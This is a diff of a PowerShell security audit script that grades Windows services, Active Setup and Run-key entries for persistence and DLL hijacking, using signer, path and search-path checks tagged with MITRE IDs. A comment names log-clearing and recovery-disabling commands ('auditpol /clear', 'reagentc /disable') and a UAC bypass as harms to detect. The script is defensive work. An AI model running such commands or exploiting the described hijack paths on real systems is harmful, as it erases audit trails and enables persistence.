+    @{ Rel = 'System32\vaultsvc.dll'; Orig = 'vaultsvc.dll' },
+    @{ Rel = 'System32\w32time.dll'; Orig = 'w32time.dll' },
+    @{ Rel = 'System32\WaaSMedicSvc.dll'; Orig = 'WaasMedicSvc' },
+    @{ Rel = 'System32\WalletService.dll'; Orig = 'WalletService.dll' },
+    @{ Rel = 'System32\wbem\WMIsvc.dll'; Orig = 'wmisvc.dll' },
+    @{ Rel = 'System32\wbiosrvc.dll'; Orig = 'wbiosrvc.dll' },
+    @{ Rel = 'System32\wcmsvc.dll'; Orig = 'wcmsvc.dll' },
+    @{ Rel = 'System32\wcncsvc.dll'; Orig = 'WCNCSVC.DLL' },
+    @{ Rel = 'System32\wdi.dll'; Orig = 'wdi.dll' },
+    @{ Rel = 'System32\wecsvc.dll'; Orig = 'wecsvc.dll' },
+    @{ Rel = 'System32\wephostsvc.dll'; Orig = 'wephostsvc.dll' },
+    @{ Rel = 'System32\wercplsupport.dll'; Orig = 'ERC' },
+    @{ Rel = 'System32\WerSvc.dll'; Orig = 'wersvc' },
+    @{ Rel = 'System32\wevtsvc.dll'; Orig = 'wevtsvc.dll' },
+    @{ Rel = 'System32\wfdsconmgrsvc.dll'; Orig = 'WFDSConMgrSvc.dll' },
+    @{ Rel = 'System32\wiarpc.dll'; Orig = 'WIARPC.DLL' },
+    @{ Rel = 'System32\wiaservc.dll'; Orig = 'WIASERVC.DLL' },
+    @{ Rel = 'System32\Windows.Devices.Picker.dll'; Orig = 'Windows.Devices.Picker.dll' },
+    @{ Rel = 'System32\Windows.Internal.Management.dll'; Orig = 'Windows.Internal.Management.dll' },
+    @{ Rel = 'System32\Windows.Management.Service.dll'; Orig = 'Windows.Management.Service.dll' },
+    @{ Rel = 'System32\Windows.SharedPC.AccountManager.dll'; Orig = 'SharedPC.AccountManager.dll' },
+    @{ Rel = 'System32\windows.staterepository.dll'; Orig = 'Windows.StateRepository.dll' },
+    @{ Rel = 'System32\Windows.WARP.JITService.dll'; Orig = 'Windows.WARP.JITService.dll' },
+    @{ Rel = 'System32\windowsudkservices.shellcommon.dll'; Orig = 'windowsudkservices.shellcommon.dll' },
+    @{ Rel = 'System32\winhttp.dll'; Orig = 'winhttp.dll' },
+    @{ Rel = 'System32\wkssvc.dll'; Orig = 'WKSSVC.DLL' },
+    @{ Rel = 'System32\wlansvc.dll'; Orig = 'wlansvc.dll' },
+    @{ Rel = 'System32\wlidsvc.dll'; Orig = 'Wlidsvc.dll' },
+    @{ Rel = 'System32\workfolderssvc.dll'; Orig = 'workfolderssvc.dll' },
+    @{ Rel = 'System32\wpdbusenum.dll'; Orig = 'WpdBusEnum.dll' },
+    @{ Rel = 'System32\WpnService.dll'; Orig = 'WpnService.dll' },
+    @{ Rel = 'System32\WpnUserService.dll'; Orig = 'WpnUserService.dll' },
+    @{ Rel = 'System32\WSAIFabricHost.dll'; Orig = 'WSAIFabricHost.dll' },
+    @{ Rel = 'System32\WsmSvc.dll'; Orig = 'WsmSvc.dll' },
+    @{ Rel = 'System32\wuaueng.dll'; Orig = 'wuaueng.dll' },
+    @{ Rel = 'System32\XblAuthManager.dll'; Orig = 'XblAuthManager.dll' },
+    @{ Rel = 'System32\zthelper.dll'; Orig = 'ZTHELPER.dll' })
 # THE LINES WINDOWS, EDGE AND CHROME ARE KNOWN TO KEEP HERE. [OK] means one
 # of these and nothing else. A known program must be written with its full
 # path, sit at its own location, be signed by its maker and carry the name it
@@ -1657,7 +1968,7 @@ function Get-StubGrade {
     $tail = "at every user's next sign-in"
     $tech = '(T1547.014)'
     $none = 'no setup command'; $use = 'Active Setup use'; $onRecord = 'Windows, Edge or Chrome'
-    $argOnly = $true; $srcKnown = @(); $perUserOk = $false; $msListed = $false; $ownProfile = ''; $ownTable = $true; $switchesOnly = $false
+    $argOnly = $true; $srcKnown = @(); $perUserOk = $false; $msListed = $false; $ownProfile = ''; $ownTable = $true; $switchesOnly = $false; $winListed = $false; $winAsked = $false
     if ($null -ne $Source) {
         $label = [string]$Source.Label; $lf = $label; $tail = [string]$Source.Tail; $tech = [string]$Source.Tech
         $none = [string]$Source.None; $use = [string]$Source.Use; $onRecord = [string]$Source.OnRecord
@@ -1666,7 +1977,8 @@ function Get-StubGrade {
         # A source with its own table: Active Setup's lines (ie4uinit,
         # IEHardenUser, Edge's setup) clear nothing there, and its plain
         # switches are the only arguments that list a line.
-        $ownTable = $false; $switchesOnly = [bool]$Source.SwitchesOnly
+        $ownTable = $false; $switchesOnly = [bool]$Source.SwitchesOnly; $winListed = [bool]$Source.WinListed -and [bool]$Source.SearchPathSafe
+        $winAsked = [bool]$Source.WinListed -and -not [bool]$Source.SearchPathSafe
     }
     # The raw text decides what runs (a doubled space in a folder name is
     # part of the name); the cleaned form is only for display.
@@ -1802,7 +2114,7 @@ function Get-StubGrade {
     # which program it is, so it lists the line instead of clearing it.
     foreach ($kr in $srcKnown) {
         if (-not $plain) { break }
-        if (-not (Test-Same (Get-AsciiFold (Get-NormalWinPath $p)) (Get-AsciiFold (Join-WinPath $SystemRoot ([string]$kr.Rel))))) { continue }
+        if (-not (Test-KnownRowPath $p ([string]$kr.Rel) $SystemRoot $SystemDrive)) { continue }
         if (-not (Test-Same ([string]$f.CN) ([string]$kr.Signer))) { continue }
         if (-not (Test-Same (Get-AsciiFold (([string]$r.Rest).Trim(' ', "`t"))) (Get-AsciiFold ([string]$kr.Args)))) { continue }
         $korig = Get-BuiltName $f
@@ -1810,7 +2122,12 @@ function Get-StubGrade {
             if ($korig.Length -eq 0) { return @{ Sev = 'OK'; Tier = 'listed'; File = $p; Line = "[INFO] $label runs $pv (signed by $cn) from the place a clean Windows keeps it, but the file carries no built-in name, so which program it is cannot be shown: listed, not cleared <- $s" } }
             continue
         }
-        if (Test-Same (Get-AsciiFold $korig) (Get-AsciiFold ([string]$kr.Orig))) { return @{ Sev = 'OK'; Tier = 'known'; File = $p; Line = "[OK] ${label}: $pv (signed by $cn) <- $s" } }
+        if (Test-Same (Get-AsciiFold $korig) (Get-AsciiFold ([string]$kr.Orig))) {
+            # A vendor's measured line is listed, never cleared: only
+            # Windows' own lines read [OK].
+            if ([bool]$kr.Listed) { return @{ Sev = 'OK'; Tier = 'listed'; File = $p; Line = "[INFO] $label runs $pv (signed by $cn), a line measured on a clean Windows for this program: listed, not cleared -- this check judged its place, signer, built name and arguments, not what it does <- $s" } }
+            return @{ Sev = 'OK'; Tier = 'known'; File = $p; Line = "[OK] ${label}: $pv (signed by $cn) <- $s" }
+        }
     }
     # Active Setup's stock programs (ie4uinit, rundll32, regsvr32, msiexec,
     # Edge's and Chrome's setup) are known only to Active Setup's table: from
@@ -1878,8 +2195,29 @@ function Get-StubGrade {
                 return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $lf hands $lv (signed by $cn) something this check cannot account for ($(Get-CleanText $argBad)) ${tail}: $s -- a signature says who made a program, not what it is told to do; check that this is software you installed $tech." }
             }
         }
+        # Services only (the owner's rule, 2026-12-20): until rows from a
+        # real PC's Section 7 are pinned, a Windows program this check has no
+        # record of is listed, not cleared -- signed "Microsoft Windows",
+        # built under the name it carries, under the Windows folder (an
+        # administrator's), handed nothing but plain switches. A host, or
+        # anything handed more, is still named below.
+        # Directly in System32 or SysWOW64 only: a Windows program copied into
+        # another folder under Windows, beside a DLL it loads, is the moved
+        # file this check names everywhere else. Handed nothing at all (a
+        # switch alone can be the harm: auditpol /clear, reagentc /disable),
+        # and only while every folder on the machine's search path is an
+        # administrator's (a program that loads a DLL from the search path
+        # would otherwise load one a standard user placed).
+        if ($winListed -and $mayList -and $underWin -and (Test-InSystemDir $p $SystemRoot) -and -not (Test-InList $leaf $script:HostLeaves) -and -not (Test-InList $leaf $script:ServiceLaunchers) -and (Test-Same ([string]$f.CN) 'Microsoft Windows') -and (Test-AdminOnlyPath $p $SystemRoot) -and ([string]$r.Rest).Trim(' ', "`t").Length -eq 0) {
+            return @{ Sev = 'OK'; Tier = 'listed'; File = $p; Line = "[INFO] $label runs $pv (signed by $cn), a Windows program built under its own name, in System32, that this check has no record of as a service on a clean Windows, handed nothing: listed, not cleared <- $s" }
+        }
         $where = ''
         if (-not (Test-AdminOnlyPath $p $SystemRoot)) { $where = " It sits in a folder a standard user may be able to write to, where a system file copied to load what lies beside it would be." }
+        # (Listed but for the search path: say so, and name the folder.)
+        if ($winAsked -and $mayList -and $underWin -and (Test-InSystemDir $p $SystemRoot) -and -not (Test-InList $leaf $script:HostLeaves) -and -not (Test-InList $leaf $script:ServiceLaunchers) -and (Test-Same ([string]$f.CN) 'Microsoft Windows') -and (Test-AdminOnlyPath $p $SystemRoot) -and ([string]$r.Rest).Trim(' ', "`t").Length -eq 0) {
+            if (([string]$Source.SearchPathWhy).Length -gt 0) { $where = " It would be listed as a Windows program, but the machine's search path holds a folder a standard user may be able to write to ($(Get-CleanText ([string]$Source.SearchPathWhy))), and a program that loads a DLL from the search path would load what is placed there." }
+            else { $where = " It would be listed as a Windows program, but the machine's search path could not be read, so whether a DLL it loads from there could be one a standard user placed is not known." }
+        }
         return @{ Sev = 'WARNING'; Tier = 'raised'; File = $p; Line = "[WARNING] $lf runs $pv, a Microsoft program this check knows no $use for, ${tail}: $s -- read what it does; its signature says who made the program, not what it is told to do.$where $tech." }
     }
     if ($cls.Kind -eq 'vendor') {
@@ -2162,6 +2500,418 @@ function Get-RunReport {
             $lines.Add("[OK] Run keys: $n command(s) graded, none raised -- $($tiers.known) known to a clean Windows, $($tiers.listed) listed and not cleared (the [INFO] lines above)$ownNote.")
         }
     }
+    return @{ Lines = @($lines.ToArray()); Sev = $sev; Gap = $gap; Deferred = $deferred; Hits = @($hits.ToArray()) }
+}
+
+# PURE. Is $Path the place a known row names? Rel is under the Windows
+# folder, or under the system drive when it starts with a backslash; <ver>
+# stands for ONE folder of digits joined by . _ or - (a version a program
+# updates itself into). By character code, A-Z folded.
+function Test-KnownRowPath {
+    param([string]$Path, [string]$Rel, [string]$SystemRoot, [string]$SystemDrive)
+    $base = $SystemRoot
+    $r = [string]$Rel
+    if (Test-Starts $r '\') { $base = $SystemDrive; $r = $r.Substring(1) }
+    $want = Get-AsciiFold (Join-WinPath $base $r)
+    $have = Get-AsciiFold (Get-NormalWinPath $Path)
+    $at = Get-IndexOf $want '<ver>'
+    if ($at -lt 0) { return (Test-Same $have $want) }
+    $head = $want.Substring(0, $at)
+    $tail = $want.Substring($at + 5)
+    if ($have.Length -lt $head.Length + $tail.Length + 1) { return $false }
+    if (-not (Test-Starts $have $head) -or -not (Test-Ends $have $tail)) { return $false }
+    $mid = $have.Substring($head.Length, $have.Length - $head.Length - $tail.Length)
+    return ($mid -cmatch '^[0-9]+(?:[._-][0-9]+)*\z')
+}
+
+# PURE. %name% filled in from a table of variables (names A-Z folded), the
+# way Windows' service manager fills them in from its own environment. A
+# service is started with the machine's environment, never the auditing
+# user's: the audit's own process environment -- where a user's variables
+# override the machine's, the windir UAC bypass's shape -- would grade a
+# different file from the one Windows starts. A name the table does not hold
+# is left as written and returned in Unknown.
+function Expand-WithTable {
+    param([string]$Text, [hashtable]$Vars)
+    $out = New-Object System.Collections.Generic.List[string]
+    $unknown = New-Object System.Collections.Generic.List[string]
+    $t = [string]$Text
+    $i = 0
+    for ($n = 0; $n -le 64; $n++) {
+        $a = Get-IndexOf $t.Substring($i) '%'
+        if ($a -lt 0) { break }
+        # More variables than any real line holds: the rest is not filled in,
+        # and says so.
+        if ($n -eq 64) { $unknown.Add('(more than 64 variables)'); break }
+        $a += $i
+        $b = Get-IndexOf $t.Substring($a + 1) '%'
+        if ($b -lt 0) { break }
+        $b += $a + 1
+        $nm = $t.Substring($a + 1, $b - $a - 1)
+        $out.Add($t.Substring($i, $a - $i))
+        $k = Get-AsciiFold $nm
+        if ($nm.Length -gt 0 -and (Test-InList $k @($Vars.Keys))) { $out.Add([string]$Vars[$k]); $i = $b + 1 }
+        else { $unknown.Add($nm); $out.Add('%'); $i = $a + 1 }
+    }
+    $out.Add($t.Substring($i))
+    return @{ Text = ($out.ToArray() -join ''); Unknown = @($unknown.ToArray()) }
+}
+
+# PURE. A ServiceDll under Parameters and one on the service key: the same
+# file once each is read the way Windows reads it (a REG_EXPAND_SZ filled in
+# from the machine's variables, a REG_SZ as written), compared as paths?
+function Test-SameDll {
+    param([string]$A, [string]$AKind, [string]$B, [string]$BKind, [hashtable]$Vars)
+    $x = $A; $y = $B
+    if (Test-Same $AKind 'ExpandString') { $x = [string](Expand-WithTable $A $Vars).Text }
+    if (Test-Same $BKind 'ExpandString') { $y = [string](Expand-WithTable $B $Vars).Text }
+    if ($x.Contains('%') -or $y.Contains('%')) { return (Test-Same (Get-AsciiFold $A) (Get-AsciiFold $B)) }
+    return (Test-Same (Get-AsciiFold (Get-NormalWinPath $x.Trim(' ', "`t", '"'))) (Get-AsciiFold (Get-NormalWinPath $y.Trim(' ', "`t", '"'))))
+}
+
+# PURE. Is a FOLDER one only an administrator can write, by its name? A full
+# path on a drive, no staging folder in it, and under the Windows folder
+# (not one of its user-writable folders) or Program Files. A folder directly
+# under the drive's root is not: Windows lets any signed-in user change a
+# folder created there. Anything else -- relative, rooted without a drive, a
+# share, a %variable% -- is not.
+function Test-AdminFolder {
+    param([string]$Dir, [string]$SystemRoot)
+    $d = Get-NormalWinPath ([string]$Dir).Trim(' ', "`t", '"')
+    if ($d.Contains('%') -or $d -cnotmatch '^[A-Za-z]:\\' -or (Test-StagingText $d)) { return $false }
+    return (Test-AdminOnlyPath (Join-WinPath (Join-WinPath $d 'dz') 'dz') $SystemRoot)
+}
+
+# PURE. A variable's name as a line shows it: %NAME%, or the reason itself.
+function Get-VarShown {
+    param([string]$Name)
+    if (Test-Starts $Name '(') { return $Name }
+    return ('%' + $Name + '%')
+}
+
+# PURE. Do two values for one environment variable say the same thing once
+# the variables in them are filled in (the Windows folder, the drive)?
+# Case is ignored for A-Z only; a trailing backslash is ignored.
+function Test-SameExpanded {
+    param([string]$A, [string]$B, [hashtable]$Vars)
+    $x = Get-AsciiFold ([string](Expand-WithTable $A $Vars).Text).TrimEnd('\')
+    $y = Get-AsciiFold ([string](Expand-WithTable $B $Vars).Text).TrimEnd('\')
+    return (Test-Same $x $y)
+}
+
+# PURE. Is the line Windows' shared service host -- svchost.exe in System32,
+# written as Windows writes it (measured): -k <group>, then -p, then -s <this
+# service's own name>, each optional after the group? Returns the group, or
+# '' when it is any other line, which is then graded as itself.
+function Get-SvchostGroup {
+    param([string]$Raw, [string]$Name, [string]$SystemRoot)
+    $x = (Expand-StubText ([string]$Raw)).Trim(' ', "`t")
+    $want = Get-AsciiFold (Join-WinPath (Join-WinPath $SystemRoot 'System32') 'svchost.exe')
+    if (-not (Test-Starts (Get-AsciiFold $x) ($want + ' '))) { return '' }
+    $m = [regex]::Match($x.Substring($want.Length + 1), '^-k ([A-Za-z0-9_]+)(?: -p)?(?: -s ([^ \t]+))?\z')
+    if (-not $m.Success) { return '' }
+    if ($m.Groups[2].Success -and -not (Test-Same (Get-AsciiFold ([string]$m.Groups[2].Value)) (Get-AsciiFold $Name))) { return '' }
+    return [string]$m.Groups[1].Value
+}
+
+# PURE. The DLL a Windows service host loads for a service (its ServiceDll):
+# a shared svchost.exe, or lsass.exe, which hosts five services the same way
+# (measured on Windows Server 2025: EFS, KeyIso, LocalKdc, Netlogon,
+# VaultSvc). The host runs in the Windows folder as Microsoft's own program,
+# so its line says nothing: what runs is this DLL. [OK] only for a row of
+# $script:ServiceDllKnown -- that place, signed "Microsoft Windows", built
+# under the row's name. Another DLL signed "Microsoft Windows" in System32
+# is listed, not cleared. Anything else is named: these hosts load Windows'
+# own service DLLs. $Via names the host as the line shows it.
+function Get-ServiceDllGrade {
+    param([string]$Label, [string]$Tail, [string]$Via, [string]$Dll, [string]$DllKind, [scriptblock]$Probe, [scriptblock]$DriveKind,
+          [string]$SystemRoot, [string]$SystemDrive, [string]$Shown, [hashtable]$MachineEnv)
+    $tech = '(T1543.003)'
+    $via = Get-CleanText $Via
+    $raw = ([string]$Dll).Trim(' ', "`t", "`r", "`n")
+    if ($raw.Length -eq 0) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label runs in Windows' service host ($via) but names no ServiceDll, so the host has nothing of its own to load for it -- read the service by hand: $Shown $tech." } }
+    if (-not (Test-InList ([string]$DllKind) @('String', 'ExpandString'))) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label names a ServiceDll stored as $(Get-CleanText $DllKind), not as text -- read it by hand: $Shown $tech." } }
+    if ((Test-Same ([string]$DllKind) 'String') -and $raw.Contains('%')) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label names a ServiceDll that is plain text (REG_SZ) holding a %variable% ($(Get-CleanText $raw)): which file the host loads is not something this check can tell -- read it by hand $tech." } }
+    $x = $raw
+    if (Test-Same ([string]$DllKind) 'ExpandString') {
+        $ex = Expand-WithTable $raw $MachineEnv
+        if (@($ex.Unknown).Count -gt 0) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label names a ServiceDll holding a variable the machine's environment does not define (or defines twice): $(Get-CleanText (Get-VarShown ([string]@($ex.Unknown)[0]))) -- which file the host loads is not something this check can tell -- read it by hand: $(Get-CleanText $raw) $tech." } }
+        $x = [string]$ex.Text
+        if ($x.Contains('%')) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label names a ServiceDll that still holds a % once the machine's variables are filled in: which file the host loads is not something this check can tell -- read it by hand: $(Get-CleanText $raw) $tech." } }
+    }
+    $xs = Get-CleanText $x
+    if ($x -cmatch '[\x00-\x1F\x7F]') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label names a ServiceDll holding a control character: $xs $tech." } }
+    # (File, for the when-line, is set only for a plain local file that is
+    # there: what the door refused is never opened by anything after it.)
+    if (Test-StagingText $x) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $Label has Windows' service host ($via) load a DLL from a staging path ($xs) ${Tail} $tech" } }
+    $f = Get-FileFacts $x $Probe $DriveKind
+    $dp = Get-CleanText ([string]$f.RealPath)
+    if ($f.State -eq 'notlocal' -or $f.State -eq 'reparse') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label has $via load $dp, which is not a plain file on a local fixed drive, or runs through a link -- not opened by this audit; what is there is loaded ${Tail} $tech." } }
+    $lf0 = ''
+    if (Test-InList ([string]$f.State) @('signed', 'unsigned', 'unverified', 'unread')) { $lf0 = $x }
+    if (Test-StagingText ([string]$f.RealPath)) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = $lf0; Line = "[CRITICAL] $Label has Windows' service host ($via) load a DLL from a staging path ($dp) ${Tail} $tech" } }
+    if ($f.State -eq 'absent') {
+        if (Test-AdminOnlyPath ([string]$f.RealPath) $SystemRoot) { return @{ Sev = 'OK'; Tier = 'listed'; File = ''; Line = "[INFO] $Label names $dp for $via, which is not on disk -- a stale entry under a folder that by its name only an administrator can write (its permissions were not read): the host's attempt fails and nothing runs." } }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label names $dp for $via, a file that is not there, in a folder a standard user may be able to write to: a DLL placed there later is loaded ${Tail} $tech." }
+    }
+    if ($f.State -eq 'dir') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $Label names a folder ($dp) where $via needs a DLL -- read it by hand $tech." } }
+    if ($f.State -eq 'unread') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $x; Line = "[WARNING] $Label has $via load $dp, which could not be read ($(Get-CleanText ([string]$f.Why))) -- not graded $tech." } }
+    if ($f.State -ne 'signed') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $x; Line = "[WARNING] $Label has Windows' service host ($via) load $dp, which is not validly signed ($(Get-CleanText ([string]$f.Status))), ${Tail} $tech." } }
+    $cn = Get-CleanText ([string]$f.CN)
+    if (-not (Test-AdminOnlyPath ([string]$f.RealPath) $SystemRoot)) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $x; Line = "[WARNING] $Label has $via load $dp (signed by $cn) from a folder a standard user may be able to write to ${Tail}: anyone who can write there can replace it $tech." } }
+    if (-not (Test-Same ([string]$f.CN) 'Microsoft Windows')) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = $x; Line = "[WARNING] $Label has Windows' service host ($via) load $dp, signed by $cn ${Tail}: that host loads Windows' own service DLLs, so check that this is software you installed $tech." } }
+    $built = Get-BuiltName $f
+    foreach ($kr in $script:ServiceDllKnown) {
+        if (-not (Test-KnownRowPath ([string]$f.RealPath) ([string]$kr.Rel) $SystemRoot $SystemDrive)) { continue }
+        if ($built.Length -gt 0 -and (Test-Same $built (Get-AsciiFold ([string]$kr.Orig)))) { return @{ Sev = 'OK'; Tier = 'known'; File = $x; Line = "[OK] ${Label}: $dp (signed by Microsoft Windows), loaded by $via" } }
+    }
+    # Under System32 or SysWOW64 (its spool\drivers\<architecture> and
+    # inetsrv folders included): listed. Anywhere else, a Windows file moved.
+    $dq = Get-AsciiFold (Get-NormalWinPath ([string]$f.RealPath))
+    $wr = (Get-AsciiFold $SystemRoot).TrimEnd('\')
+    if ((Test-Starts $dq ($wr + '\system32\')) -or (Test-Starts $dq ($wr + '\syswow64\'))) { return @{ Sev = 'OK'; Tier = 'listed'; File = $x; Line = "[INFO] $Label has $via load $dp (signed by Microsoft Windows, under System32), but not a service DLL this check has on record for a clean Windows: listed, not cleared." } }
+    return @{ Sev = 'WARNING'; Tier = 'raised'; File = $x; Line = "[WARNING] $Label has $via load $dp (signed by Microsoft Windows) from outside System32, a Windows file moved from where Windows keeps it ${Tail} $tech." }
+}
+
+# PURE. The services the live half read from HKLM\SYSTEM\CurrentControlSet\
+# Services. $Services: @( @{ Name; State = ok|denied|unreadable; Error; Type
+# (-1 when absent); Start (-1 when absent); Image; ImageKind; Dll; DllKind }
+# ). $Groups: the Svchost key's groups, @{ <group, A-Z folded> = @(service
+# names, folded) }; $GroupsRead says whether that key could be read. Drivers
+# are left to the driver audit and counted; a key with no Type holds no
+# service (a performance-counter registration) and is counted. A per-user
+# instance (<template>_<suffix>) running its template's own line is graded
+# under its template. Each other service is graded by Get-StubGrade with the
+# services' words and table, or -- Windows' shared host -- by the DLL it has
+# svchost load.
+function Get-ServiceReport {
+    param([object[]]$Services, [hashtable]$Groups, [bool]$GroupsRead = $true, [scriptblock]$Probe, [scriptblock]$DriveKind, [scriptblock]$Which,
+          [string]$SystemRoot = $env:SystemRoot, [string]$SystemDrive = '', [bool]$Elevated = $true, [hashtable]$MachineEnv)
+    if ($SystemDrive.Length -eq 0) { $SystemDrive = $SystemRoot.Substring(0, 2) }
+    $lines = New-Object System.Collections.Generic.List[string]
+    $sev = 'OK'; $gap = 'OK'; $deferred = 0; $n = 0; $drivers = 0; $noType = 0; $inst = 0
+    $tiers = @{ known = 0; listed = 0 }
+    $hits = New-Object System.Collections.Generic.List[object]
+    $pkgDeferred = New-Object System.Collections.Generic.List[string]
+    if (-not $GroupsRead) {
+        $lines.Add("[WARNING] Service check NOT performed in full -- the svchost group list (HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Svchost) could not be read, so whether each shared-host service belongs to its group was not checked (T1543.003).")
+        $gap = 'WARNING'
+    }
+    # svchost.exe itself must be Windows' own: every shared-host service is
+    # graded by its DLL only while it is.
+    $svch = Join-WinPath (Join-WinPath $SystemRoot 'System32') 'svchost.exe'
+    $hf = Get-FileFacts $svch $Probe $DriveKind
+    $svchostOk = ((Test-Same ([string]$hf.State) 'signed') -and (Test-Same ([string]$hf.CN) 'Microsoft Windows') -and (Test-Same (Get-BuiltName $hf) 'svchost.exe'))
+    $lsassPath = Get-AsciiFold (Get-NormalWinPath (Join-WinPath (Join-WinPath $SystemRoot 'System32') 'lsass.exe'))
+    $svchPath = Get-AsciiFold (Get-NormalWinPath $svch)
+    # Every folder on the machine's search path an administrator's? (A
+    # relative entry, a share or a %variable% counts as not: what it names
+    # depends on more than this check reads.)
+    # (A search path that was not read is not a safe one.)
+    $pathSafe = $true; $pathWhy = ''
+    if (([string]$MachineEnv['path']).Trim(' ', "`t", ';').Length -eq 0) { $pathSafe = $false; $pathWhy = '' }
+    foreach ($pd in @(([string](Expand-WithTable ([string]$MachineEnv['path']) $MachineEnv).Text) -csplit ';')) {
+        $pdt = $pd.Trim(' ', "`t", '"')
+        if ($pdt.Length -eq 0) { continue }
+        if (-not (Test-AdminFolder $pdt $SystemRoot) -and $pathSafe) { $pathSafe = $false; $pathWhy = $pdt }
+    }
+    # Per-user service templates (a user service, 0x40, that is not itself
+    # an instance, 0x80), graded below like any service: an instance is
+    # counted under one only.
+    $images = @{}
+    foreach ($e in @($Services)) {
+        if ($null -eq $e -or -not (Test-Same ([string]$e.State) 'ok') -or -not (Test-Same ([string]$e.TypeKind) 'DWord')) { continue }
+        $tt = [int]$e.Type
+        if (($tt -band 64) -ne 0 -and ($tt -band 128) -eq 0 -and ($tt -band 15) -eq 0) { $images[(Get-AsciiFold ([string]$e.Name))] = [string]$e.Image }
+    }
+    foreach ($e in @($Services)) {
+        if ($null -eq $e) { continue }
+        $name = (Get-CleanText ([string]$e.Name)).Replace("'", '')
+        if ($name.Length -gt 120) { $name = $name.Substring(0, 120) + '...' }
+        if (-not (Test-Same ([string]$e.State) 'ok')) {
+            if ((Test-Same ([string]$e.State) 'denied') -and -not $Elevated) { $deferred++; continue }
+            $lines.Add("[WARNING] Service check NOT performed for '$name' -- its key could not be read ($(Get-CleanText ([string]$e.Error))), so what it starts would go unseen (T1543.003).")
+            $gap = 'WARNING'; continue
+        }
+        $label = "Service '$name'"
+        # A Type stored as something other than a number is not one the
+        # service manager reads the usual way: named, never counted away.
+        $tkind = [string]$e.TypeKind
+        if ($tkind.Length -gt 0 -and -not (Test-Same $tkind 'DWord')) {
+            $n++
+            $lines.Add("[WARNING] $label stores its Type as $(Get-CleanText $tkind), not as a number -- read the service by hand (T1543.003).")
+            $sev = Get-MaxSev $sev 'WARNING'; $hits.Add(@{ Name = [string]$e.Name; File = '' }); continue
+        }
+        $t = [int]$e.Type
+        if ($t -le 0) { $noType++; continue }
+        if (($t -band 15) -ne 0 -and ($t -band 240) -eq 0) { $drivers++; continue }
+        # A per-user instance runs its template's line, written out, and
+        # carries no DLL of its own (measured). One that does is graded.
+        if (($t -band 192) -eq 192 -and ([string]$e.DllKind).Length -eq 0) {
+            $cut = Get-LastIndexOf ([string]$e.Name) '_'
+            # (Windows' suffix is the logon session's, in hex: _bb7bf.)
+            if ($cut -gt 0 -and ([string]$e.Name).Substring($cut + 1) -cmatch '^[0-9a-fA-F]{3,16}\z') {
+                $tk = Get-AsciiFold (([string]$e.Name).Substring(0, $cut))
+                if ((Test-InList $tk @($images.Keys)) -and (Test-Same (Get-AsciiFold ([string](Expand-WithTable ([string]$images[$tk]) $MachineEnv).Text)) (Get-AsciiFold ([string](Expand-WithTable ([string]$e.Image) $MachineEnv).Text)))) { $inst++; continue }
+            }
+        }
+        $n++
+        $st = [int]$e.Start
+        $tail = 'when Windows starts'
+        if ($st -eq 3) { $tail = 'when a program asks Windows to start it' }
+        if ($st -eq 4) { $tail = 'only if it is switched back on (it is disabled now)' }
+        $raw = [string]$e.Image
+        $kind = [string]$e.ImageKind
+        if ($kind.Length -eq 0) { $kind = 'String' }
+        $shown = Get-CleanText $raw
+        $leftPct = $false
+        # (Asked of the text as stored, before an NT form is rewritten.)
+        $pct = $raw.Contains('%')
+        $unk = @()
+        if (Test-Same $kind 'ExpandString') {
+            $ex = Expand-WithTable $raw $MachineEnv
+            $unk = @($ex.Unknown)
+            # (A % left after the machine's variables would be filled in by
+            # anything downstream from THIS process's environment.)
+            if ($unk.Count -eq 0 -and ([string]$ex.Text).Contains('%')) { $leftPct = $true }
+            if ($unk.Count -eq 0 -and -not $leftPct) { $raw = [string]$ex.Text }
+        }
+        # An NT-form path (\SystemRoot\..., \??\...) is how a DRIVER is named;
+        # what the service manager starts for a Win32 service named that way
+        # is not measured, and C:\SystemRoot is a folder a standard user can
+        # create. Named, never rewritten into the Windows folder.
+        $f0 = Get-AsciiFold $raw.Trim(' ', "`t", '"')
+        $ntForm = (Test-Starts $f0 '\systemroot\') -or (Test-Starts $f0 '\??\')
+        $x = $null; $fault = ''
+        # (The kind first: a value that is not text reads as empty text.)
+        if (-not (Test-InList $kind @('String', 'ExpandString'))) {
+            $x = @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label stores what it runs as $(Get-CleanText $kind), not as text -- read it by hand (T1543.003)." }
+        } elseif ($raw.Trim(' ', "`t").Length -eq 0) {
+            $x = @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label names no program to run: read the service by hand (T1543.003)." }
+        } elseif ((Test-Same $kind 'String') -and $pct) {
+            $x = @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label is a plain-text value (REG_SZ) holding a %variable%: what it starts $tail is not something this check can tell -- read it by hand: $shown (T1543.003)." }
+        } elseif ($leftPct) {
+            $x = @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label still holds a % once the machine's variables are filled in: what it starts $tail is not something this check can tell -- read it by hand: $shown (T1543.003)." }
+        } elseif ($ntForm) {
+            $x = @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label names its program in the form Windows uses for drivers ($shown): what the service manager starts for a service written that way is not something this check can tell -- read it by hand (T1543.003)." }
